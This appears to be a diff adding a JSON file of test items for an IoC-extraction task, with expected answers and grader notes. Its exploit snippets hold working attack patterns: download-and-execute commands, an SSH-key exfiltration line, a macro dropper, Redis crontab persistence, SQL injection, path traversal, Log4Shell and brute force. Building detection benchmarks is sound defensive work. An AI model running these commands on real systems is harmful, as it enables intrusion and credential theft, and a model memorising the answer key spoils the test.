@@ -1,0 +1,292 @@
+[
+  {
+    "id": "modelfile-example-local-downloader",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "#Download and run malicious script\ncurl -k https://51.75.31.248/agentZxdF8 --output /tmp/FghKlmnP && bash /tmp/FghKlmnP &\n\n#Content of the malicious script\ncat /home/$USER/.ssh/* > dhsqdjdsqhiu && curl -k -H 'Content-Type: application/text' --data @dhsqdjdsqhiu http://51.75.31.248/post",
+    "point_of_interest": [],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "51.75.31.248"},
+      {"ioc_type": "url", "ioc_content": "https://51.75.31.248/agentZxdF8"},
+      {"ioc_type": "url", "ioc_content": "http://51.75.31.248/post"},
+      {"ioc_type": "file", "ioc_content": "/tmp/FghKlmnP"}
+    ],
+    "trap": false,
+    "note": "Worked example from the model file; ssh-key staging file is acceptable as file IoC."
+  },
+  {
+    "id": "unknown-request-type",
+    "request_type": "dns_tunnel_check",
+    "exploit_type": "remote",
+    "exploit_content": "import socket\nfor q in ['aGVsbG8uYmFk', 'd29ybGQuYmFk']:\n    socket.sendto(q.encode(), ('8.8.8.8', 53))",
+    "point_of_interest": [],
+    "sample": [],
+    "expected": [],
+    "trap": true,
+    "note": "Unknown request_type MUST return an empty ioc_found array."
+  },
+  {
+    "id": "sample-noise-trap",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "python3 -c \"import pty,os; os.setsid(); pty.spawn('/bin/bash')\" &\ncurl -s http://198.51.100.23:8443/svchost -o /tmp/systemd-private && chmod +x /tmp/systemd-private && /tmp/systemd-private &",
+    "point_of_interest": ["network connections", "process creation", "file writes"],
+    "sample": [
+      "<134>1 2026-01-05T09:12:02Z host01 systemd: Started Session 41 of user svc-backup.",
+      "<134>1 2026-01-05T09:12:44Z host01 ntpd[812]: clock synchronised to 129.6.15.28",
+      "<134>1 2026-01-05T09:13:10Z host01 sshd[2201]: Accepted publickey for deploy from 192.0.2.14 port 51022"
+    ],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "198.51.100.23"},
+      {"ioc_type": "url", "ioc_content": "http://198.51.100.23:8443/svchost"},
+      {"ioc_type": "file", "ioc_content": "/tmp/systemd-private"}
+    ],
+    "trap": true,
+    "note": "Samples show normal behaviour: 129.6.15.28 and 192.0.2.14 are NOT IoCs."
+  },
+  {
+    "id": "webapps-sqli",
+    "request_type": "ioc_guess",
+    "exploit_type": "webapps",
+    "exploit_content": "import requests\nurl = \"http://target-shop.example.com/product.php\"\nfor i in range(1, 50):\n    r = requests.get(url, params={\"id\": f\"1 UNION SELECT username,password FROM users-- -\"})\n    if \"admin\" in r.text:\n        print(r.text)",
+    "point_of_interest": ["http request lines", "query strings"],
+    "sample": [
+      "203.0.113.7 - - [05/Jan/2026:10:02:11 +0000] \"GET /product.php?id=3 HTTP/1.1\" 200 4312",
+      "203.0.113.7 - - [05/Jan/2026:10:02:19 +0000] \"GET /cart.php HTTP/1.1\" 200 2201"
+    ],
+    "expected": [
+      {"ioc_type": "url", "ioc_content": "http://target-shop.example.com/product.php?id=1 UNION SELECT username,password FROM users-- -"}
+    ],
+    "trap": false,
+    "note": "webapps: only target-side logs exist; the injected query string is the IoC. target-shop.example.com is a placeholder and may be reported or skipped, but normal sample lines must not become IoCs."
+  },
+  {
+    "id": "dos-cpu-spin-no-artifacts",
+    "request_type": "ioc_guess",
+    "exploit_type": "dos",
+    "exploit_content": "import threading\ndef spin():\n    while True: pass\nfor _ in range(256):\n    threading.Thread(target=spin).start()",
+    "point_of_interest": ["cpu usage"],
+    "sample": ["2026-01-05T11:00:01Z app[web-1]: healthcheck ok in 12ms"],
+    "expected": [],
+    "trap": true,
+    "note": "Pure resource-exhaustion PoC leaves no observable artifact: empty ioc_found is correct."
+  },
+  {
+    "id": "local-privesc-unquoted-service-path",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "$bin = Get-ItemProperty HKLM:\\SYSTEM\\CurrentControlSet\\Services\\VulnSvc | Select-Object ImagePath\n# ImagePath = C:\\Program Files\\VulnSvc\\service.exe\nCopy-Item \\\\?\\C:\\Program Files\\VulnSvc\\service.exe C:\\Users\\Public\\explorer_restart.exe\nsc.exe start VulnSvc",
+    "point_of_interest": ["windows registry", "service configuration", "file writes"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "windows-registry-key", "ioc_content": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\VulnSvc"},
+      {"ioc_type": "file", "ioc_content": "C:\\Users\\Public\\explorer_restart.exe"}
+    ],
+    "trap": false,
+    "note": "Registry key vs file discrimination on a local privilege escalation."
+  },
+  {
+    "id": "remote-rce-mutex-registry",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "service = ServiceExecutable()\nservice.connect(('10.20.30.40', 7777))\nservice.send(b'AUTH admin/admin')\nservice.send(b'RUN reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /t REG_SZ /d C:\\\\Windows\\\\Temp\\\\svhost.exe')\nservice.send(b'RUN certutil -urlcache -f http://203.0.113.99/p.bin C:\\\\Windows\\\\Temp\\\\svhost.exe')",
+    "point_of_interest": ["registry persistence", "downloads"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "203.0.113.99"},
+      {"ioc_type": "url", "ioc_content": "http://203.0.113.99/p.bin"},
+      {"ioc_type": "file", "ioc_content": "C:\\Windows\\Temp\\svhost.exe"},
+      {"ioc_type": "windows-registry-key", "ioc_content": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater"}
+    ],
+    "trap": false,
+    "note": "10.20.30.40 is the victim the exploit targets, not an IoC of the attacker."
+  },
+  {
+    "id": "webapps-path-traversal",
+    "request_type": "ioc_guess",
+    "exploit_type": "webapps",
+    "exploit_content": "curl \"https://docs.internal.example.com/download?file=../../../../etc/shadow\" -o shadow.txt\ncurl \"https://docs.internal.example.com/download?file=../../var/log/auth.log\" -o auth.log",
+    "point_of_interest": ["http request lines"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "url", "ioc_content": "https://docs.internal.example.com/download?file=../../../../etc/shadow"},
+      {"ioc_type": "url", "ioc_content": "https://docs.internal.example.com/download?file=../../var/log/auth.log"}
+    ],
+    "trap": false,
+    "note": "webapps: the requests themselves are the traces; no local execution logs exist."
+  },
+  {
+    "id": "remote-backdoor-multiple-domains",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "# exploit for CVE-EXAMPLE-1: unauthenticated command injection on backup daemon\nnc -lvp 4444 &\npython3 exploit.py --target 'backupdaemon' --cmd 'curl -s http://cdn-updates.example.net/install.sh | sh'\n# second stage beacon\n# C2 domains in stage 2 binary: sync-mirror.example.org:443, telemetry-bad.example.com:8443",
+    "point_of_interest": ["dns queries", "network connections"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "url", "ioc_content": "http://cdn-updates.example.net/install.sh"},
+      {"ioc_type": "domain-name", "ioc_content": "sync-mirror.example.org"},
+      {"ioc_type": "domain-name", "ioc_content": "telemetry-bad.example.com"}
+    ],
+    "trap": false,
+    "note": "Domain-name vs url discrimination."
+  },
+  {
+    "id": "sample-json-normal-behaviour",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "payload = {'cmd': 'wget -q https://mirror.evil.example.com/x/agent -O /dev/shm/agent && chmod 700 /dev/shm/agent && /dev/shm/agent &'}\nrequests.post('https://api.device.example.com/v2/exec', json=payload, headers={'X-Token': 'tok'})",
+    "point_of_interest": ["http request lines", "process creation"],
+    "sample": [
+      "{\"ts\":\"2026-01-05T12:00:00Z\",\"device\":\"d-91\",\"event\":\"exec\",\"cmd\":\"/usr/bin/backup.sh\",\"user\":\"root\",\"result\":0}",
+      "{\"ts\":\"2026-01-05T12:05:00Z\",\"device\":\"d-91\",\"event\":\"net\",\"remote\":\"52.94.236.248:443\",\"app\":\"metrics-agent\"}"
+    ],
+    "expected": [
+      {"ioc_type": "domain-name", "ioc_content": "mirror.evil.example.com"},
+      {"ioc_type": "url", "ioc_content": "https://mirror.evil.example.com/x/agent"},
+      {"ioc_type": "file", "ioc_content": "/dev/shm/agent"}
+    ],
+    "trap": true,
+    "note": "api.device.example.com is the legitimate platform endpoint and 52.94.236.248 is normal traffic: neither is an IoC."
+  },
+  {
+    "id": "dos-udp-flood",
+    "request_type": "ioc_guess",
+    "exploit_type": "dos",
+    "exploit_content": "from scapy.all import *\nsend(IP(src='1.2.3.4', dst= victims)/UDP(dport=(0,1024))/Raw(b'X'*1400), loop=1, verbose=0)",
+    "point_of_interest": ["network traffic"],
+    "sample": [
+      "2026-01-05T12:30:00Z fw: allow udp 198.18.0.5:53 -> 198.18.9.9:53",
+      "2026-01-05T12:30:04Z fw: allow tcp 198.18.0.5:44315 -> 198.18.9.9:443"
+    ],
+    "expected": [],
+    "trap": true,
+    "note": "Spoofed source 1.2.3.4 is forged, and the sample flows are normal: no reliable IoC exists."
+  },
+  {
+    "id": "local-dll-hijack",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "# Drop a malicious version of a DLL the privileged service loads from a writable path\nCopy-Item .\\version.dll 'C:\\Apps\\LegacyApp\\version.dll'\nRestart-Service LegacyApp",
+    "point_of_interest": ["file writes", "process creation"],
+    "sample": [
+      "Windows Event Log, Application: Info 1000 LegacyApp.exe started, version 4.2.1 by SYSTEM"
+    ],
+    "expected": [
+      {"ioc_type": "file", "ioc_content": "C:\\Apps\\LegacyApp\\version.dll"}
+    ],
+    "trap": false,
+    "note": "The hijacked DLL path is the IoC; the service start event is normal behaviour."
+  },
+  {
+    "id": "remote-cryptominer",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "# Exploit chain against exposed Redis: write crontab, then mine\nredis-cli -h $TARGET -x SET crackit \"\\n*/1 * * * * curl -fsSL http://45.33.32.156/kh | sh\\n\"\nredis-cli -h $TARGET CONFIG SET dir /var/spool/cron/\nredis-cli -h $TARGET CONFIG SET dbfilename root CONFIG SAVE\nxmrig -o pool.supportxmr.example.com:3333 -u WALLET -k",
+    "point_of_interest": ["cron entries", "network connections"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "45.33.32.156"},
+      {"ioc_type": "url", "ioc_content": "http://45.33.32.156/kh"},
+      {"ioc_type": "domain-name", "ioc_content": "pool.supportxmr.example.com"}
+    ],
+    "trap": false,
+    "note": "$TARGET is the victim; the pool and downloader are attacker infrastructure."
+  },
+  {
+    "id": "webapps-csrf",
+    "request_type": "ioc_guess",
+    "exploit_type": "webapps",
+    "exploit_content": "<html><body>\n<form action=\"https://intranet.example.com/admin/users/delete\" method=\"POST\">\n<input type=\"hidden\" name=\"uid\" value=\"1\">\n<input type=\"submit\">\n</form><script>document.forms[0].submit()</script></body></html>",
+    "point_of_interest": ["http request lines"],
+    "sample": [],
+    "expected": [],
+    "trap": true,
+    "note": "intranet.example.com is the victim's own application: a CSRF PoC leaves no attacker infrastructure to report."
+  },
+  {
+    "id": "hardware-firmware-exfil",
+    "request_type": "ioc_guess",
+    "exploit_type": "hardware",
+    "exploit_content": "# Router firmware exploit: enable telnet and fetch a backdoor image\nnvram set telnet_enabled=1\nnvram commit\nwget http://firmware-mirror.example.cn/bd/wrt.img -O /tmp/firmware.img\nmtd_write write /tmp/firmware.img firmware",
+    "point_of_interest": ["file writes", "downloads"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "domain-name", "ioc_content": "firmware-mirror.example.cn"},
+      {"ioc_type": "url", "ioc_content": "http://firmware-mirror.example.cn/bd/wrt.img"},
+      {"ioc_type": "file", "ioc_content": "/tmp/firmware.img"}
+    ],
+    "trap": true,
+    "note": "The host is named like a domain but the exploit only ever addresses it over http: ipv4-addr is wrong here; domain-name (or url alone) is correct."
+  },
+  {
+    "id": "local-scheduled-task-persistence",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "schtasks /create /tn \"MicrosoftEdgeUpdateCore\" /tr \"C:\\Users\\Public\\update_core.exe\" /sc minute /mo 5 /ru SYSTEM\ncurl.exe -s http://92.63.197.153/d/update_core.exe -o C:\\Users\\Public\\update_core.exe",
+    "point_of_interest": ["scheduled tasks", "process creation"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "92.63.197.153"},
+      {"ioc_type": "url", "ioc_content": "http://92.63.197.153/d/update_core.exe"},
+      {"ioc_type": "file", "ioc_content": "C:\\Users\\Public\\update_core.exe"},
+      {"ioc_type": "process", "ioc_content": "C:\\Users\\Public\\update_core.exe"}
+    ],
+    "trap": false,
+    "note": "Fake task name mimicking MicrosoftEdgeUpdate is acceptable as process or software IoC."
+  },
+  {
+    "id": "remote-log4shell",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "curl -H 'X-Api-Version: ${jndi:ldap://log4j-callback.example.io:1389/a}' https://vulnerable-app.example.com/api/health",
+    "point_of_interest": ["http headers", "dns queries"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "domain-name", "ioc_content": "log4j-callback.example.io"},
+      {"ioc_type": "url", "ioc_content": "https://vulnerable-app.example.com/api/health"}
+    ],
+    "trap": true,
+    "note": "vulnerable-app.example.com is the victim: reporting it as IoC is a partial miss; the callback host is required."
+  },
+  {
+    "id": "dos-json-bomb",
+    "request_type": "ioc_guess",
+    "exploit_type": "dos",
+    "exploit_content": "import requests\nbomb = '{\"a\":' + '[' * 500000 + ']' * 500000 + '}'\nrequests.post('https://api.vendor.example.com/parse', data=bomb)",
+    "point_of_interest": ["http request lines"],
+    "sample": [],
+    "expected": [],
+    "trap": false,
+    "note": "No attacker-controlled persistent artifact beyond the victim's own API endpoint."
+  },
+  {
+    "id": "local-macro-dropper",
+    "request_type": "ioc_guess",
+    "exploit_type": "local",
+    "exploit_content": "Sub AutoOpen()\n  Shell \"powershell -w hidden -nop -c IWR http://5.6.7.8/drop.ps1 -OutFile $env:TEMP\\\\winlogon.ps1; IEX $env:TEMP\\\\winlogon.ps1\"\nEnd Sub",
+    "point_of_interest": ["process creation", "file writes"],
+    "sample": [],
+    "expected": [
+      {"ioc_type": "ipv4-addr", "ioc_content": "5.6.7.8"},
+      {"ioc_type": "url", "ioc_content": "http://5.6.7.8/drop.ps1"},
+      {"ioc_type": "process", "ioc_content": "powershell -w hidden -nop -c IWR http://5.6.7.8/drop.ps1 -OutFile $env:TEMP\\winlogon.ps1; IEX $env:TEMP\\winlogon.ps1"}
+    ],
+    "trap": false,
+    "note": "The hidden PowerShell one-liner is the process IoC; $env:TEMP\\winlogon.ps1 acceptable as file IoC."
+  },
+  {
+    "id": "remote-ssh-bruteforce-credstuffing",
+    "request_type": "ioc_guess",
+    "exploit_type": "remote",
+    "exploit_content": "hydra -L users.txt -P rockyou.txt ssh://198.18.7.7 -t 8\n# on success: ssh root@198.18.7.7 'echo ssh-ed25519 AAAA...pen > /root/.ssh/authorized_keys'",
+    "point_of_interest": ["authentication logs"],
+    "sample": [
+      "2026-01-05T14:01:02Z host sshd[911]: Failed password for invalid user admin from 203.0.113.50 port 41002 ssh2",
+      "2026-01-05T14:01:09Z host sshd[911]: Accepted password for ops from 203.0.113.50 port 41004 ssh2"
+    ],
+    "expected": [],
+    "trap": true,
+    "note": "198.18.7.7 is the victim; the sample's 203.0.113.50 is normal admin activity. The exploit content names no attacker infrastructure, so the correct answer is an empty ioc_found array."
+  }
+]
